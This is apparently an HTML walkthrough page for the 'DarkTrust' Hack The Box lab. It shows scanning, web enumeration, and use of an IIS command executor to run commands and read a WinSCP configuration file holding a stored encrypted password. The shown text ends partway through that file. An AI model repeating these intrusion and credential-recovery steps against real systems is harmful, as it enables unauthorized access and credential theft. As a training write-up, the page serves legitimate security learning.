@@ -1,0 +1,996 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8" /><meta name="viewport" content="width=device-width, initial-scale=1" />
+<meta name="description" content="DarkTrust Hack The Box walkthrough: IIS command execution, recovered WinSCP credentials, RDP access, and Windows privilege escalation." /><title>DarkTrust | Yoinked by Yoinkas</title><link rel="stylesheet" href="../../assets/styles.css" /><link rel="stylesheet" href="../../assets/writeup-studio.css" /><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet"></head><body class="ws-doc">
+<header class="site-header"><div class="container"><a class="logo" href="../../index.html">Yoinked by Yoinkas</a><nav class="nav"><a href="../../cybersecurity.html">CyberSecurity</a><a class="nav-current" href="../../hacking.html">Hacking</a><a href="../../index.html#about">About</a></nav></div></header>
+<main><section class="section"><article class="container post darktrust-post"><p class="meta">Hack The Box &middot; Medium &middot; Windows</p>
+<h1>DarkTrust</h1><figure class="cover"><img class="post-cover" src="assets/cover-b-mxqe2fuz-1.jpg" alt="DarkTrust Hack The Box machine cover"><figcaption>DarkTrust machine artwork.</figcaption></figure><p class="hero-summary">This walkthrough follows DarkTrust from IIS and ASP.NET enumeration through credential recovery, RDP access, and a local privilege escalation to SYSTEM.</p><div class="info-grid"><div><h3>Quick facts</h3><ul><li>Difficulty: Medium</li>
+<li>OS: Windows</li><li>Slug: darktrust</li></ul></div></div>
+<pre><code>root in HTB/MAChines/DarkTrust took 6s 
+❯ nmap -sC -sV -vv -T4 -p- -Pn 10.129.204.113 | tee nmap.scan 
+Host discovery disabled (-Pn). All addresses will be marked &#39;up&#39; and scan times may be slower.
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-11 01:05 -0500
+NSE: Loaded 158 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 01:05
+Completed NSE at 01:05, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 01:05
+Completed NSE at 01:05, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 01:05
+Completed NSE at 01:05, 0.00s elapsed
+Initiating Parallel DNS resolution of 1 host. at 01:05
+Completed Parallel DNS resolution of 1 host. at 01:05, 0.50s elapsed
+Initiating SYN Stealth Scan at 01:05
+Scanning 10.129.204.113 [65535 ports]
+Discovered open port 443/tcp on 10.129.204.113
+Discovered open port 3389/tcp on 10.129.204.113
+SYN Stealth Scan Timing: About 26.28% done; ETC: 01:07 (0:01:27 remaining)
+SYN Stealth Scan Timing: About 53.43% done; ETC: 01:07 (0:01:10 remaining)
+Completed SYN Stealth Scan at 01:07, 136.66s elapsed (65535 total ports)
+Initiating Service scan at 01:07
+Scanning 2 services on 10.129.204.113
+Completed Service scan at 01:07, 27.33s elapsed (2 services on 1 host)
+NSE: Script scanning 10.129.204.113.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 5.22s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 1.57s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 0.00s elapsed
+Nmap scan report for 10.129.204.113
+Host is up, received user-set (0.041s latency).
+Scanned at 2026-12-11 01:05:04 EST for 172s
+Not shown: 65533 filtered tcp ports (no-response)
+PORT     STATE SERVICE       REASON          VERSION
+443/tcp  open  ssl/https?    syn-ack ttl 127
+| ssl-cert: Subject: commonName=DarkTrust
+| Subject Alternative Name: DNS:DarkTrust
+| Issuer: commonName=DarkTrust
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-12-10T05:40:49
+| Not valid after:  2126-12-10T05:50:44
+| MD5:     78f7 2130 512e 413c 65f3 da98 4bd8 12db
+| SHA-1:   58c7 e9ea ada3 a0ff 64c7 baca f12f af44 3141 e3f2
+| SHA-256: 8b3d 25a0 f004 e6f3 b8c0 4d85 cdc5 755c 2a46 4327 179f ec90 4070 43ab f2c5 de8e
+| -----BEGIN CERTIFICATE-----
+| MIIDGjCCAgKgAwIBAgIQGVXVuc6CpaxCL2f+/b501DANBgkqhkiG9w0BAQsFADAU
+| MRIwEAYDVQQDDAlEYXJrVHJ1c3QwIBcNMjYxMjEwMDU0MDQ5WhgPMjEyNjEyMTAw
+| NTUwNDRaMBQxEjAQBgNVBAMMCURhcmtUcnVzdDCCASIwDQYJKoZIhvcNAQEBBQAD
+| ggEPADCCAQoCggEBAMrrmHk/QYYhOpviErxPkyVjGD6aTD+RT8GkFb07VJlIHHdX
+| hZRG0z5AMvpnvlYThILUoh+a5AXexZ2RL8Frp4vdkMmRrHDtDb1JC7eQdlcDoNTT
+| Buq8Oi+tjH1PqoiqhrEdd+uly0UBVIjOJZK+tJcAYlfxmortLQCV05AYuW4soSu/
+| tckXawDIuHliY/OiZAwT7GNO/HQBf4u3dpK0nOuL9x/KQNllfLOfiitMP3e+mI+q
+| tdsz+gCFaAXnvc6mGKnKbszv0Sxr52q5Vh2fZag5a+NLP2gzXR0KcYoucMKk2aea
+| u+Om3tiZh9Qu5hG7lF7Nu6967gtYWDUhDfdKaNkCAwEAAaNmMGQwDgYDVR0PAQH/
+| BAQDAgWgMB0GA1UdJQQWMBQGCCsGAQUFBwMCBggrBgEFBQcDATAUBgNVHREEDTAL
+| gglEYXJrVHJ1c3QwHQYDVR0OBBYEFPcbV1049bGbr/2p1EtJjiPmqRYBMA0GCSqG
+| SIb3DQEBCwUAA4IBAQAAPmLTGimdv994gobzLyYgp09skGtrebbed7AAvJ7ZXuZB
+| OPvg1VfG+PiTonqv1pthaKiC4o/0ViH6DfGFMH7VKs9StvITcytmx+rHua6yVMVu
+| glt4BM7nV3TydGpGBFblD0AGHQBAflveFafALoJQQCIOEuEHRUKlzBQAO9TsGHGB
+| tK5ohVzIxRmHlx+PqwK9H9ktOol1dBlIVTVv6E0JvzZjXl07YDddAesbDTH+V9IK
+| 6HTux5i3apjxcQWFKMFU7P4sYAngBoRw+QuPFYw/tS/ENo1wKVqQGVm4kgkg4m7r
+| us9xKgXzOOjjjiQIDNgXScoIddTU+GXYjTh9Yin4
+|_-----END CERTIFICATE-----
+| tls-alpn: 
+|   h2
+|_  http/1.1
+|_ssl-date: TLS randomness does not represent time
+3389/tcp open  ms-wbt-server syn-ack ttl 127 Microsoft Terminal Services
+|_ssl-date: TLS randomness does not represent time
+| rdp-ntlm-info: 
+|   Target_Name: DARKTRUST
+|   NetBIOS_Domain_Name: DARKTRUST
+|   NetBIOS_Computer_Name: DARKTRUST
+|   DNS_Domain_Name: DarkTrust
+|   DNS_Computer_Name: DarkTrust
+|   Product_Version: 10.0.26100
+|_  System_Time: 2026-12-16T17:18:45+00:00
+| ssl-cert: Subject: commonName=DarkTrust
+| Issuer: commonName=DarkTrust
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-12-08T15:20:03
+| Not valid after:  2027-06-09T15:20:03
+| MD5:     7960 8a6c 343c 3d49 ff09 b51f f686 8c90
+| SHA-1:   002c 4f61 d944 63b1 4f85 9ba5 a387 2284 e64e 92eb
+| SHA-256: 91e3 c440 9933 863c 0a9d 51bc 26af deba 637e 4422 8893 8332 b675 90f2 b904 f272
+| -----BEGIN CERTIFICATE-----
+| MIIC1jCCAb6gAwIBAgIQYDb4t6ny+YxFS/z9aIuuHTANBgkqhkiG9w0BAQsFADAU
+| MRIwEAYDVQQDEwlEYXJrVHJ1c3QwHhcNMjYxMjA4MTUyMDAzWhcNMjcwNjA5MTUy
+| MDAzWjAUMRIwEAYDVQQDEwlEYXJrVHJ1c3QwggEiMA0GCSqGSIb3DQEBAQUAA4IB
+| DwAwggEKAoIBAQCxc6biF6BKz1NmRe81x7GLVvfMZPa88ARzvGaZ4D6V63t823IJ
+| /AYnwHAF6Xeo77QoJ9fAwP4B4CM5mxELxv9fms95XYElvfAJpjqev39/GhozrN8K
+| ONhCGPVWdSl+yQ7xRJdCAzL/FiN8sdjAPiykJBIPLkR06v4R8A7dXE2C+FLIR0EV
+| 01YnCjWzihb05wD9hA39UgRTuK3oaIRpSTFNUXDE/PpHvgX3MYDjAbZAYQU14Ngp
+| d5oJZ6Bvez2za5Dw+J5pW3irmHwk7GCJN+ufz8daMQQGfQmzroLzjQ4Q9ynzuzqW
+| W4aKgsTcKO6ZjZyEWenUOMq5nPaUnHlO6kNFAgMBAAGjJDAiMBMGA1UdJQQMMAoG
+| CCsGAQUFBwMBMAsGA1UdDwQEAwIEMDANBgkqhkiG9w0BAQsFAAOCAQEAdqgruRdh
+| DFRgnWucpW2ZhgmKrYRDEP6JLLkWIFB69TPxMeh58T5LrI0WKvqVkRWpvJyIHqdy
+| dgiHuJkUm6rXLQLS8zgI+qi89Y+MTU79J0qfqioet3x+OFJow7cuaRwvEBp5A3mJ
+| EFESHSkvUZRwQtNCmyoiw8m4vzUs0BKvolkoSSjbLQBobxk0DCorGBLDccutu/rN
+| Xb9JI7qdXTy7+uiLHH78pLUXKyx+E1i5iDTmlr6vJcFx4sMhTzl2fFaqHAQvk5Sc
+| akVIcKAtmknGn+PieU7WEOaQVKlyCRh0azIIKoyiS2Man1rka14HCbO7X4cacDbs
+| sM+RoYpKbjZhDQ==
+|_-----END CERTIFICATE-----
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: 5d11h10m55s
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 01:07
+Completed NSE at 01:07, 0.00s elapsed
+Read data files from: /usr/share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 171.66 seconds
+           Raw packets sent: 131168 (5.771MB) | Rcvd: 100 (4.400KB)</code></pre>
+<p>This full TCP scan checks every port, asks Nmap to identify services and run its default scripts, and saves a copy to <code>nmap.scan</code>. The useful result is a very small exposed surface: HTTPS on 443 and RDP on 3389. <code>-Pn</code> skips host discovery, which helps when the target blocks ping probes.</p>
+<pre><code>root in /home/yoinkas 
+❯       feroxbuster --url &quot;https://DarkTrust.htb&quot; --wordlist /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt --threads 100 --extensions &quot;php,txt&quot; --random-agent --insecure
+
+                                                                                                                    
+ ___  ___  __   __     __      __         __   ___
+|__  |__  |__) |__) | /  `    /  \ \_/ | |  \ |__
+|    |___ |  \ |  \ | \__,    \__/ / \ | |__/ |___
+by Ben &quot;epi&quot; Risher 🤓                 ver: 2.13.1
+───────────────────────────┬──────────────────────
+ 🎯  Target Url            │ https://darktrust.htb/
+ 🚩  In-Scope Url          │ darktrust.htb
+ 🚀  Threads               │ 100
+ 📖  Wordlist              │ /usr/share/wordlists/seclists.bak/Discovery/Web-Content/raft-large-directories.txt
+ 👌  Status Codes          │ All Status Codes!
+ 💥  Timeout (secs)        │ 7
+ 🦡  User-Agent            │ Random
+ 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+ 🔎  Extract Links         │ true
+ 💲  Extensions            │ [php, txt]
+ 🏁  HTTP methods          │ [GET]
+ 🔓  Insecure              │ true
+ 🔃  Recursion Depth       │ 4
+ 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+───────────────────────────┴──────────────────────
+ 🏁  Press [ENTER] to use the Scan Management Menu™
+──────────────────────────────────────────────────
+404      GET       29l       95w     1245c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+301      GET        2l       10w      159c https://darktrust.htb/aspnet_client =&gt; https://darktrust.htb/aspnet_client/
+200      GET      227l      765w    10722c https://darktrust.htb/
+301      GET        2l       10w      159c https://darktrust.htb/Aspnet_client =&gt; https://darktrust.htb/Aspnet_client/
+301      GET        2l       10w      159c https://darktrust.htb/aspnet_Client =&gt; https://darktrust.htb/aspnet_Client/
+301      GET        2l       10w      170c https://darktrust.htb/aspnet_client/system_web =&gt; https://darktrust.htb/aspnet_client/system_web/
+301      GET        2l       10w      159c https://darktrust.htb/ASPNET_CLIENT =&gt; https://darktrust.htb/ASPNET_CLIENT/
+301      GET        2l       10w      170c https://darktrust.htb/Aspnet_client/system_web =&gt; https://darktrust.htb/Aspnet_client/system_web/
+301      GET        2l       10w      170c https://darktrust.htb/aspnet_Client/system_web =&gt; https://darktrust.htb/aspnet_Client/system_web/
+301      GET        2l       10w      159c https://darktrust.htb/Aspnet_Client =&gt; https://darktrust.htb/Aspnet_Client/
+301      GET        2l       10w      170c https://darktrust.htb/ASPNET_CLIENT/system_web =&gt; https://darktrust.htb/ASPNET_CLIENT/system_web/
+301      GET        2l       10w      170c https://darktrust.htb/Aspnet_Client/system_web =&gt; https://darktrust.htb/Aspnet_Client/system_web/
+[####################] - 18m  2055441/2055441 0s      found:11      errors:1      
+[####################] - 12m   186849/186849  249/s   https://darktrust.htb/ 
+[####################] - 13m   186849/186849  248/s   https://darktrust.htb/aspnet_client/ 
+[####################] - 14m   186849/186849  225/s   https://darktrust.htb/Aspnet_client/ 
+[####################] - 15m   186849/186849  213/s   https://darktrust.htb/aspnet_Client/ 
+[####################] - 15m   186849/186849  208/s   https://darktrust.htb/aspnet_client/system_web/ 
+[####################] - 15m   186849/186849  206/s   https://darktrust.htb/ASPNET_CLIENT/ 
+[####################] - 15m   186849/186849  205/s   https://darktrust.htb/Aspnet_client/system_web/ 
+[####################] - 15m   186849/186849  210/s   https://darktrust.htb/aspnet_Client/system_web/ 
+[####################] - 14m   186849/186849  218/s   https://darktrust.htb/Aspnet_Client/ 
+[####################] - 13m   186849/186849  233/s   https://darktrust.htb/ASPNET_CLIENT/system_web/ 
+[####################] - 11m   186849/186849  290/s   https://darktrust.htb/Aspnet_Client/system_web/</code></pre>
+<p>Feroxbuster searches the HTTPS site for common paths using the Raft directory list. It checks PHP and TXT extensions, follows discoveries recursively, and uses an unverified TLS connection because the lab certificate is not trusted. Treat any discovered path as a lead to inspect, not proof of a vulnerability.</p>
+<pre><code>root in /home/yoinkas took 2m54s 
+❯ for h in localhost DARKTRUST DarkTrust darktrust.htb admin.darktrust.htb portal.darktrust.htb intranet.darktrust.htb; do
+  echo &quot;== $h ==&quot;
+  curl -sk -o /dev/null -w &quot;%{http_code}  %{size_download}\n&quot; -H &quot;Host: $h&quot; https://10.129.204.113/
+done
+== localhost ==
+200  10647
+== DARKTRUST ==
+200  10647
+== DarkTrust ==
+200  10647
+== darktrust.htb ==
+200  10647
+== admin.darktrust.htb ==
+200  10647
+== portal.darktrust.htb ==
+200  10647
+== intranet.darktrust.htb ==
+200  10647</code></pre>
+<p>This loop sends the same HTTPS request with different Host headers to test whether the site serves name based virtual hosts. Every candidate returned the same status and byte count, so this test did not distinguish a hidden hostname; it only shows those requests reached similar sized responses.</p>
+<pre><code>ot in /home/yoinkas 
+❯ # NTLM info already gathered; also:
+nxc rdp 10.129.204.113
+# Check for NLA / restricted admin / encryption details
+nmap -p3389 --script rdp-enum-encryption,rdp-vuln-ms12-020 10.129.204.113
+RDP         10.129.204.113  3389   DARKTRUST        [*] Windows 10 or Windows Server 2016 Build 26100 (name:DARKTRUST) (domain:DarkTrust) (nla:False)
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-11 01:59 -0500
+Nmap scan report for DarkTrust.htb (10.129.204.113)
+Host is up (0.070s latency).
+
+PORT     STATE SERVICE
+3389/tcp open  ms-wbt-server
+| rdp-enum-encryption: 
+|   Security layer
+|     CredSSP (NLA): SUCCESS
+|     CredSSP with Early User Auth: SUCCESS
+|     RDSTLS: SUCCESS
+|     SSL: SUCCESS
+|_  RDP Protocol Version: Unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 2.83 seconds
+                                                                                                                    
+
+root in /home/yoinkas took 12s 
+❯</code></pre>
+<p>NetExec identifies the RDP host and reports NLA as disabled. The Nmap RDP script in the same block reports CredSSP negotiation as successful, which appears inconsistent. Keep both observations in the writeup and verify the exact RDP security settings before drawing a firm conclusion.</p>
+<pre><code>root in HTB/MAChines/DarkTrust 
+❯ whatweb -a 3 https://10.129.204.113 --user-agent &quot;Mozilla/5.0&quot;
+curl -skI https://10.129.204.113/
+https://10.129.204.113 [200 OK] ASP_NET[4.0.30319], Country[RESERVED][ZZ], Email[inquiries@darktrust.com], HTML5, HTTPServer[Microsoft-IIS/10.0], IP[10.129.204.113], Microsoft-IIS[10.0], Title[DarkTrust Advisory], X-Powered-By[ASP.NET]
+HTTP/2 200 
+cache-control: private
+content-length: 10647
+content-type: text/html; charset=utf-8
+server: Microsoft-IIS/10.0
+x-aspnet-version: 4.0.30319
+x-powered-by: ASP.NET
+date: Wed, 16 Dec 2026 18:15:36 GMT</code></pre>
+<p>WhatWeb and the response headers fingerprint the web stack: IIS 10, ASP.NET, and the legacy .NET Framework version 4.0.30319. The site title and contact email tie the response to DarkTrust. This narrows follow up research toward classic ASP.NET and IIS behavior.</p>
+<p><br></p>
+<pre><code>root in WinSCPPasswdExtractor on  master is 📦 v1.3.0 via 🐍 v3.14.10 
+❯ cd /home/yoinkas/HACKER/TOOLS/WinSCPPasswdExtractor
+source venv/bin/activate
+
+pip install .
+
+# now run it — either the console script:
+WinSCPPasswdExtractor --path /path/to/WinSCP.ini
+
+# or the script directly (metadata is now present):
+python3 winscppasswdextractor/WinSCPPasswdExtractor.py --path /path/to/WinSCP.ini
+
+deactivate</code></pre>
+<p>These commands install the WinSCP password extractor into an isolated Python environment, then show two equivalent ways to run it against a saved WinSCP configuration file. This block is setup guidance; the actual recovered credential appears later in block 15.</p>
+<pre><code>███╗   ██╗███████╗███╗   ███╗███████╗███████╗██╗███████╗    ██╗  ██╗
+    ████╗  ██║██╔════╝████╗ ████║██╔════╝██╔════╝██║██╔════╝    ╚██╗██╔╝
+    ██╔██╗ ██║█████╗  ██╔████╔██║█████╗  ███████╗██║███████╗     ╚███╔╝
+    ██║╚██╗██║██╔══╝  ██║╚██╔╝██║██╔══╝  ╚════██║██║╚════██║     ██╔██╗
+    ██║ ╚████║███████╗██║ ╚═╝ ██║███████╗███████║██║███████║    ██╔╝ ██╗
+    ╚═╝  ╚═══╝╚══════╝╚═╝     ╚═╝╚══════╝╚══════╝╚═╝╚══════╝    ╚═╝  ╚═╝
+                  CVE-2026-142748 | COMMAND EXECUTOR
+                       [ ORPHEUS-IIS ]
+            Authorized use only - Do not use in production
+
+──────────────────────────────────────────────────────────────────────
+  [▶] Carrier discovery and execution engine ready...
+──────────────────────────────────────────────────────────────────────
+
+  ├─ Target: https://10.129.204.113
+  ├─ Mode: Single command
+  ├─ Engine: cmd
+
+══════════════════════════════════════════════════════════════════════
+  [▶] Discovering a working WinSxS carrier
+══════════════════════════════════════════════════════════════════════
+
+  [✓] Vulnerable: code ran on DARKTRUST.
+  ├─ WinSxS: x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx
+  ├─ Base: /
+
+══════════════════════════════════════════════════════════════════════
+  [▶] Command execution
+══════════════════════════════════════════════════════════════════════</code></pre>
+<p>This is the ORPHEUS-IIS command executor banner and its target details. It identifies an ASP.NET runtime file used as the command execution carrier. The banner alone is not evidence that a command ran; block 11 contains the resulting command output.</p>
+<pre><code>███╗   ██╗███████╗███╗   ███╗███████╗███████╗██╗███████╗    ██╗  ██╗
+    ████╗  ██║██╔════╝████╗ ████║██╔════╝██╔════╝██║██╔════╝    ╚██╗██╔╝
+    ██╔██╗ ██║█████╗  ██╔████╔██║█████╗  ███████╗██║███████╗     ╚███╔╝
+    ██║╚██╗██║██╔══╝  ██║╚██╔╝██║██╔══╝  ╚════██║██║╚════██║     ██╔██╗
+    ██║ ╚████║███████╗██║ ╚═╝ ██║███████╗███████║██║███████║    ██╔╝ ██╗
+    ╚═╝  ╚═══╝╚══════╝╚═╝     ╚═╝╚══════╝╚══════╝╚═╝╚══════╝    ╚═╝  ╚═╝
+                  CVE-2026-142748 | COMMAND EXECUTOR
+                       [ ORPHEUS-IIS ]
+            Authorized use only - Do not use in production
+
+──────────────────────────────────────────────────────────────────────
+  [▶] Carrier discovery and execution engine ready...
+──────────────────────────────────────────────────────────────────────
+
+  ├─ Target: https://10.129.204.113
+  ├─ Mode: Interactive
+  ├─ Engine: cmd
+  ├─ TrustFall: type :trustfall to verify local prerequisites
+  ├─ LPE helper: available in ORPHEUS folder
+
+══════════════════════════════════════════════════════════════════════
+  [▶] Discovering a working WinSxS carrier
+══════════════════════════════════════════════════════════════════════
+
+  [✓] Vulnerable: code ran on DARKTRUST.
+  ├─ WinSxS: x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx
+  ├─ Base: /
+
+══════════════════════════════════════════════════════════════════════
+  [▶] Command execution
+══════════════════════════════════════════════════════════════════════
+  ORPHEUS CMD&gt; dir
+  ├─ Output path: %TEMP%\
+  │  Volume in drive C has no label.
+  │  Volume Serial Number is 8406-6C33
+  │ 
+  │  Directory of c:\Windows\System32\inetsrv
+  │ 
+  │ 12/09/2026  05:11 AM    &lt;DIR&gt;          .
+  │ 12/16/2026  09:15 AM    &lt;DIR&gt;          ..
+  │ 12/09/2026  03:38 AM           143,360 appcmd.exe
+  │ 03/31/2024  10:59 PM             3,940 appcmd.xml
+  │ 12/09/2026  03:38 AM           167,936 AppHostNavigators.dll
+  │ 12/09/2026  04:05 AM           102,400 apphostsvc.dll
+  │ 12/09/2026  03:38 AM           413,696 appobj.dll
+  │ 12/09/2026  03:38 AM           159,744 aspnetca.exe
+  │ 12/09/2026  04:05 AM            69,632 authanon.dll
+  │ 09/05/2024  08:03 PM            53,248 cachfile.dll
+  │ 12/09/2026  04:05 AM            77,824 cachhttp.dll
+  │ 12/09/2026  04:05 AM            40,960 cachtokn.dll
+  │ 12/09/2026  03:38 AM            40,960 cachuri.dll
+  │ 12/09/2026  04:05 AM            81,920 compstat.dll
+  │ 12/09/2026  04:05 AM    &lt;DIR&gt;          config
+  │ 12/09/2026  04:05 AM            69,632 custerr.dll
+  │ 12/09/2026  04:05 AM            45,056 defdoc.dll
+  │ 12/09/2026  04:05 AM            53,248 dirlist.dll
+  │ 12/09/2026  04:05 AM    &lt;DIR&gt;          en
+  │ 12/09/2026  04:05 AM    &lt;DIR&gt;          en-US
+  │ 12/09/2026  05:11 AM            98,304 filter.dll
+  │ 12/09/2026  04:05 AM            65,536 gzip.dll
+  │ 12/09/2026  03:38 AM            45,056 httpmib.dll
+  │ 12/09/2026  03:38 AM            45,056 hwebcore.dll
+  │ 12/09/2026  03:38 AM           348,160 iiscore.dll
+  │ 12/09/2026  03:38 AM           131,072 iisreg.dll
+  │ 12/09/2026  03:38 AM           241,664 iisres.dll
+  │ 12/09/2026  03:38 AM            61,440 iisrstas.exe
+  │ 12/09/2026  03:38 AM           208,896 iissetup.exe
+  │ 12/09/2026  03:38 AM            81,920 iissyspr.dll
+  │ 12/09/2026  04:05 AM            14,848 iisual.exe
+  │ 12/09/2026  03:38 AM           344,064 iisutil.dll
+  │ 12/09/2026  03:39 AM           622,592 iisw3adm.dll
+  │ 12/09/2026  05:11 AM           155,648 isapi.dll
+  │ 12/09/2026  04:05 AM            69,632 loghttp.dll
+  │ 12/09/2026  03:38 AM            69,632 modrqflt.dll
+  │ 12/09/2026  03:38 AM           524,288 nativerd.dll
+  │ 12/09/2026  04:05 AM            53,248 protsup.dll
+  │ 12/09/2026  03:38 AM            61,440 rsca.dll
+  │ 12/09/2026  03:38 AM            77,824 rscaext.dll
+  │ 12/09/2026  04:05 AM            65,536 static.dll
+  │ 12/09/2026  03:38 AM           200,704 uihelper.dll
+  │ 12/09/2026  05:11 AM            45,056 validcfg.dll
+  │ 12/09/2026  03:38 AM            36,864 w3ctrlps.dll
+  │ 12/09/2026  03:38 AM            57,344 w3ctrs.dll
+  │ 12/09/2026  03:38 AM           143,360 w3dt.dll
+  │ 12/09/2026  04:05 AM           118,784 w3logsvc.dll
+  │ 12/09/2026  03:39 AM            53,248 w3tp.dll
+  │ 12/09/2026  03:39 AM            49,152 w3wp.exe
+  │ 12/09/2026  03:39 AM           102,400 w3wphost.dll
+  │ 12/09/2026  03:39 AM            57,344 wbhstipm.dll
+  │ 12/09/2026  03:39 AM            53,248 wbhst_pm.dll
+  │ 12/09/2026  03:38 AM           180,224 XPath.dll
+  │               48 File(s)      6,007,140 bytes
+  │                5 Dir(s)   8,199,311,360 bytes free
+  ├─ stderr:
+  │  
+  ORPHEUS CMD&gt;</code></pre>
+<p>The executor runs a directory listing in IIS’s <code>inetsrv</code> folder. The output confirms commands are being run on the Windows host through the web application path and shows the IIS installation files. A directory listing does not by itself establish administrator privileges.</p>
+<pre><code>RPHEUS CMD&gt; type &quot;C:\Program Files\WinSCP\WinSCP.ini&quot;
+  ├─ Output path: %TEMP%\
+  │ [Configuration]
+  │ JumpList=sarah@dc.darktrust.htb
+  │ 
+  │ [Sessions\sarah@dc.darktrust.htb]
+  │ HostName=dc.darktrust.htb
+  │ UserName=sarah
+  │ Password=A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53
+  │ 
+  │ [Configuration\Interface]
+  │ RandomSeedFile=%25APPDATA%25%5Cwinscp.rnd
+  │ PuttyRegistryStorageKey=Software%5CSimonTatham%5CPuTTY
+  │ ConfirmOverwriting=1
+  │ ConfirmResume=1
+  │ AutoReadDirectoryAfterOp=1
+  │ SessionReopenAuto=5000
+  │ SessionReopenBackground=2000
+  │ SessionReopenTimeout=0
+  │ SessionReopenAutoStall=60000
+  │ TunnelLocalPortNumberLow=50000
+  │ TunnelLocalPortNumberHigh=50099
+  │ CacheDirectoryChangesMaxSize=100
+  │ ShowFtpWelcomeMessage=0
+  │ ExternalIpAddress=
+  │ LocalPortNumberMin=0
+  │ LocalPortNumberMax=0
+  │ TryFtpWhenSshFails=1
+  │ ParallelDurationThreshold=10
+  │ MimeTypes=
+  │ DontReloadMoreThanSessions=1000
+  │ ScriptProgressFileNameLimit=25
+  │ QueueTransfersLimit=2
+  │ ParallelTransferThreshold=-1
+  │ KeyVersion=0
+  │ SshHostCAsFromPuTTY=0
+  │ HttpsCertificateValidation=0
+  │ SynchronizationChecksumAlgs=
+  │ CollectUsage=0
+  │ CertificateStorage=
+  │ AWSAPI=
+  │ ChecksumCommands=
+  │ AuthAgent=0
+  │ ContinueOnError=0
+  │ ConfirmCommandSession=1
+  │ SynchronizeParams=66
+  │ SynchronizeOptions=5
+  │ SynchronizeModeAuto=-1
+  │ SynchronizeMode=0
+  │ MaxWatchDirectories=500
+  │ QueueBootstrap=0
+  │ QueueKeepDoneItems=1
+  │ QueueKeepDoneItemsFor=15
+  │ QueueAutoPopup=1
+  │ QueueRememberPassword=1
+  │ PuttySession=WinSCP%20temporary%20session
+  │ PuttyPath=%25ProgramFiles%25%5CPuTTY%5Cputty.exe
+  │ UsePuttyPwFile=2
+  │ PuttyPassword=0
+  │ TelnetForFtpInPutty=1
+  │ IgnoreCancelBeforeFinish=DFBC9A785634023F
+  │ BeepOnFinish=0
+  │ BeepOnFinishAfter=176CC1166CC1363F
+  │ BeepSound=SystemDefault
+  │ KeepUpToDateChangeDelay=500
+  │ ChecksumAlg=sha1
+  │ SessionReopenAutoIdle=9000
+  │ SessionReopenAutoIdleOn=1
+  │ SessionReopenAutoInactive=0
+  │ SessionSilentDisconnect=0
+  │ Interface=0
+  │ ConfirmExitOnCompletion=1
+  │ SynchronizeSummary=1
+  │ SessionColors=
+  │ FontColors=
+  │ CopyShortCutHintShown=0
+  │ HttpForWebDAV=0
+  │ DefaultFixedWidthFontName=
+  │ DefaultFixedWidthFontSize=0
+  │ CopyOnDoubleClick=2
+  │ CopyOnDoubleClickConfirmation=0
+  │ AlwaysRespectDoubleClickAction=0
+  │ DDDisableMove=0
+  │ DDTransferConfirmation2=2
+  │ DDTemporaryDirectory=
+  │ DDDrives=
+  │ DDWarnLackOfTempSpace=1
+  │ DDWarnLackOfTempSpaceRatio=9A9999999999F13F
+  │ DeleteToRecycleBin=1
+  │ DimmHiddenFiles=1
+  │ RenameWholeName=0
+  │ SelectDirectories=0
+  │ SelectMask=*.*
+  │ ShowHiddenFiles=0
+  │ FormatSizeBytes=1
+  │ PanelSearch=0
+  │ ShowInaccesibleDirectories=1
+  │ ConfirmTransferring=1
+  │ ConfirmDeleting=1
+  │ ConfirmRecycling=1
+  │ ConfirmClosingSession=1
+  │ AutoStartSession=
+  │ UseLocationProfiles=0
+  │ UseSharedBookmarks=0
+  │ LocaleSafe=0
+  │ DDFakeFile=1
+  │ DDExtTimeout=1000
+  │ DefaultDirIsHome=1
+  │ TemporaryDirectoryAppendSession=0
+  │ TemporaryDirectoryAppendPath=1
+  │ TemporaryDirectoryDeterministic=0
+  │ TemporaryDirectoryCleanup=1
+  │ ConfirmTemporaryDirectoryCleanup=1
+  │ PreservePanelState=1
+  │ DarkTheme=2
+  │ LastStoredSession=sarah@dc.darktrust.htb
+  │ AutoSaveWorkspace=0
+  │ AutoSaveWorkspacePasswords=0
+  │ AutoWorkspace=
+  │ WorkspaceConnectAll=0
+  │ PathInCaption=0
+  │ SessionTabNameFormat=2
+  │ MinimizeToTray=0
